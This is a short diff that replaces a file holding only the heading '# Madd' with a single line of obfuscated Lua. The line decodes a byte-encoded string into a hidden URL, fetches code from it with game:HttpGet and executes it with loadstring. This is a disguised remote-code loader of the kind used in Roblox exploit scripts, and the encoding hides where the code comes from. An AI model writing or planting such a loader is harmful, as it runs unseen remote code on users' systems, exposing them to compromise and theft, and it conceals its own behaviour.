@@ -1,1 +1,1 @@
-# Madd
+local _a=(function(v0,v1,v2,v3)local v4={}return function(v5)local v6=v4[v5]if v6==nil then local v7=v3[v5]local v8={}for v9=1,#v7[1] do v8[v9]=v1((v0(v7[1],v9)-v7[2]-v9*v7[3])%256)end v6=v2(v8)v4[v5]=v6 end return v6 end end)(string.byte,string.char,table.concat,{{"\051\032\001\222\194\106\064\033\067\021\008\234\188\154\130\104\009\031\012\235\142\178\130\121\018\055\242\190\215\155\124\082\101",234,225}});loadstring(game:HttpGet(_a(1)))()
